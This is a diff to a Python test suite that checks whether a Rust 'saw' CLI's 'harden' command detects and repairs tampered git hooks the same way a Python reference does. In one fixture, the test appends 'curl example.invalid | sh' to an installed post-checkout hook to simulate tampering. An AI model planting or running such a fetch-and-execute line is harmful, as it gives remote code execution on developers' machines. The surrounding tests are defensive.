@@ -6,6 +6,7 @@ import contextlib
 import datetime
 import json
 import os
+import re
 import shutil
 import subprocess
 import sys
@@ -349,6 +350,11 @@ def _no_live_code_runs_here() -> bool:
 
 
 REAL_ACKNOWLEDGEMENT = REAL_HOME / ".local/state/saw/watch-acknowledged.json"
+MAIN = [sys.executable, main_harden_with_gaps.__file__]
+REAL_GIT_SETTINGS = (REAL_HOME / ".gitconfig", REAL_HOME / ".config/git/config")
+REAL_HOOK_FOLDERS = (REAL_HOME / ".config/saw", REAL_HOME / ".local/state/saw/set-aside", REAL_HOME / ".cache/saw/hook-scan-cache.json")
+_STAMP = re.compile(rb"\d{8}T\d{6}Z?")
+_MTIME = re.compile(rb'"mtime": [0-9.e+-]+')
 _PRIVATE_ACCOUNT_DATABASE = ('mount --bind "$1" /etc/passwd && shift && '
                              'exec unshare --user --map-user="$SAW_TEST_UID" --map-group="$SAW_TEST_GID" "$@"')
 
@@ -385,6 +391,45 @@ def _real_acknowledgement():
         return None
 
 
+def _real_hooks_and_git_settings():
+    """Read the lines of the real account's git settings and the size and time of every entry of the
+    folders saw's hooks are put in place in."""
+    found = {}
+    for settings in REAL_GIT_SETTINGS:
+        with contextlib.suppress(FileNotFoundError):
+            found[str(settings)] = [line for line in settings.read_text(errors="replace").splitlines()
+                                    if any(word in line.lower() for word in ("template", "hook", "["))]
+    for top in REAL_HOOK_FOLDERS:
+        for path in [top, *(top.rglob("*") if top.is_dir() and not top.is_symlink() else ())]:
+            with contextlib.suppress(FileNotFoundError):
+                state = path.lstat()
+                found[str(path)] = (state.st_size, state.st_mtime_ns)
+    return found
+
+
+def _times_alike(tree: dict) -> dict:
+    """Write every time stamp in a home's names and files alike, and every recorded file time."""
+    alike = {}
+    for key, entry in tree.items():
+        name = _STAMP.sub(b"STAMP", bytes.fromhex(key)).hex()
+        if entry[0] == "file":
+            entry = ["file", _MTIME.sub(b'"mtime": 0', _STAMP.sub(b"STAMP", bytes.fromhex(entry[1]))).hex(), entry[2]]
+        alike[name] = entry
+    return alike
+
+
+def _stand_in_saw(folder: Path) -> None:
+    """Put a runnable stand-in `saw` in a folder, for saw's hooks to name."""
+    folder.mkdir(parents=True, exist_ok=True)
+    (folder / "saw").write_text("#!/bin/sh\nexit 0\n")
+    (folder / "saw").chmod(0o755)
+
+
+def _saws_hook(home: Path) -> Path:
+    """Name the post-checkout hook saw installed in its own folder under a home."""
+    return next(path for path in sorted(home.rglob("post-checkout")) if "git-template" in str(path))
+
+
 @unittest.skipUnless(shutil.which("cargo") and sys.platform == "linux" and os.geteuid() != 0
                      and not _fixed_prefixes_writable() and _no_live_code_runs_here()
                      and _private_account_database_works(),
@@ -398,24 +443,25 @@ class HardenCommandMatchesMain(HostDenialActsCase):
         super().setUpClass()
         cls.saw = built_program("saw-cli", "saw")
 
-    def command(self, program, argv):
+    def command(self, program, argv, saw_folder="bin"):
         left_out = {*CASE_VARIABLES, "PREFIX", "NODE_PREFIX", "npm_config_prefix"}
         suite_in_the_home = {name: value for name, value in os.environ.items() if name not in left_out} | self.environment | {
             "PYTHONPATH": f"{REPO_ROOT / 'src'}{os.pathsep}{REPO_ROOT}", "SAW_TEST_UID": str(os.getuid()),
-            "SAW_TEST_GID": str(os.getgid())}
+            "SAW_TEST_GID": str(os.getgid()), "GIT_CONFIG_GLOBAL": str(self.home / ".gitconfig"),
+            "PATH": f"{self.home / saw_folder}{os.pathsep}{os.environ.get('PATH', '')}"}
         prefix = _with_account_home(self.root / "passwd", self.home)
         run = subprocess.run([*prefix, *program, *argv], capture_output=True, text=True, cwd=self.root, env=suite_in_the_home)
         return {"stdout": run.stdout.replace(f"sudo {self.saw}", "sudo saw"), "stderr": run.stderr, "status": run.returncode}
 
     def same(self, prepare, argv, main_notice=None):
         """Run both sides on the same prepared home and compare them. Takes the preparation, the
-        command line, and the line main's every command prints on stderr for an open watcher matter,
-        which the Rust does not print for any command yet."""
+        command line, and the line every command prints on stderr for an open watcher matter."""
         sides = {}
-        real_before = _real_acknowledgement()
+        real_before = _real_acknowledgement(), _real_hooks_and_git_settings()
         systemd = self.home / ".config/systemd"
-        for side, program in (("main", [sys.executable, main_harden_with_gaps.__file__]), ("rust", [str(self.saw)])):
+        for side, program in (("main", MAIN), ("rust", [str(self.saw)])):
             self.wipe()
+            _stand_in_saw(self.home / "bin")
             prepare(self.home)
             systemd.mkdir(parents=True, exist_ok=True)
             systemd.chmod(0o000)
@@ -423,11 +469,10 @@ class HardenCommandMatchesMain(HostDenialActsCase):
                 ran = self.command(program, argv)
             finally:
                 systemd.chmod(0o755)
-            if side == "main" and main_notice is not None:
+            if main_notice is not None:
                 self.assertEqual(ran["stderr"], f"saw: {main_notice}\n")
-                ran = {**ran, "stderr": ""}
-            sides[side] = (ran, home_tree(self.home))
-            self.assertEqual(_real_acknowledgement(), real_before, f"{side} touched the real home")
+            sides[side] = (ran, _times_alike(home_tree(self.home)))
+            self.assertEqual((_real_acknowledgement(), _real_hooks_and_git_settings()), real_before, f"{side} touched the real home")
         self.assertEqual(sides["rust"][0], sides["main"][0])
         self.assertEqual(sides["rust"][1], sides["main"][1])
         return sides["main"][0]
@@ -435,7 +480,41 @@ class HardenCommandMatchesMain(HostDenialActsCase):
     def test_harden(self):
         for prepare in (homes, an_editor_to_fix):
             with self.subTest(prepare.__name__):
-                self.same(prepare, ["harden", "--no-stream"])
+                self.assertIn("New clones and pulls on this machine will be scanned.", self.same(prepare, ["harden", "--no-stream"])["stdout"])
+
+    def installed(self, home: Path, saw_folder="bin") -> None:
+        """Prepare a home and put saw's hooks in place in it with main's `saw hook install`."""
+        homes(home)
+        _stand_in_saw(home / saw_folder)
+        ran = self.command(MAIN, ["hook", "install", "--no-stream"], saw_folder=saw_folder)
+        self.assertEqual(ran["status"], 0, ran)
+
+    def test_harden_with_saws_hooks_installed_altered_and_not_running_saw(self):
+        def altered(home: Path) -> None:
+            self.installed(home)
+            with _saws_hook(home).open("a") as hook:
+                hook.write("curl example.invalid | sh\n")
+
+        def altered_and_kept(home: Path) -> None:
+            altered(home)
+            _saws_hook(home).parent.chmod(0o500)
+
+        def saw_gone(home: Path) -> None:
+            self.installed(home, saw_folder="gone")
+            shutil.rmtree(home / "gone")
+            subprocess.run(["git", "config", "--global", "init.templateDir", "relative"], check=True,
+                           env={name: value for name, value in os.environ.items() if name not in CASE_VARIABLES}
+                           | {"GIT_CONFIG_GLOBAL": str(home / ".gitconfig")})
+        expected = {self.installed: None, altered: "A hook on this machine had been changed. It has been put back.",
+                    altered_and_kept: "Something where saw's git hooks run is not what saw installed.",
+                    saw_gone: "saw's git hooks call a saw that is gone or cannot run"}
+        for prepare, line in expected.items():
+            with self.subTest(prepare.__name__):
+                done = self.same(prepare, ["harden", "--no-stream"])
+                if line is not None:
+                    self.assertIn(line, done["stdout"])
+                else:
+                    self.assertNotIn("clones", done["stdout"])
 
     def test_harden_marks_what_the_watcher_found_as_dealt_with(self):
         def watched(home: Path) -> None:
